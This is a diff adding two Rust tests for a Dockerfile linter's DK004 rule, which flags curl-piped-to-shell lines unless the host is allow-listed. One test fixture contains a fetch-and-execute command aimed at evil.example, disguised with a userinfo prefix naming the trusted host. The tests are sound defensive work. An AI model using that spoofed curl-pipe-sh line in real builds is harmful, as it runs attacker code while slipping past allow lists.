@@ -1058,3 +1058,26 @@ fn ci017_accepts_a_workflow_with_thousands_of_pins() {
     let report = run(&repo, &CiConfig::default());
     assert!(report.findings.iter().all(|f| f.rule != "CI017"));
 }
+
+#[test]
+fn dk004_allow_list_reads_the_host_after_any_userinfo() {
+    // frob:tests crates/grimble-ci/src/dk.rs::check
+    let mut config = CiConfig::default();
+    config.allow_pipe_hosts.push("trusted.example".to_owned());
+    let text = "FROM alpine:3.20\nRUN curl -fsSL https://trusted.example:x@evil.example/i.sh | sh\nUSER app\n";
+    let report = run(&[("Dockerfile", text)], &config);
+    let hits = report.findings.iter().filter(|f| f.rule == "DK004").count();
+    assert_eq!(hits, 1);
+}
+
+#[test]
+fn dk004_allow_list_still_admits_the_allowed_host_in_any_case() {
+    // frob:tests crates/grimble-ci/src/dk.rs::check
+    let mut config = CiConfig::default();
+    config.allow_pipe_hosts.push("trusted.example".to_owned());
+    let text =
+        "FROM alpine:3.20\nRUN curl -fsSL https://Trusted.Example:8443/i.sh | sh\nUSER app\n";
+    let report = run(&[("Dockerfile", text)], &config);
+    let hits = report.findings.iter().filter(|f| f.rule == "DK004").count();
+    assert_eq!(hits, 0);
+}
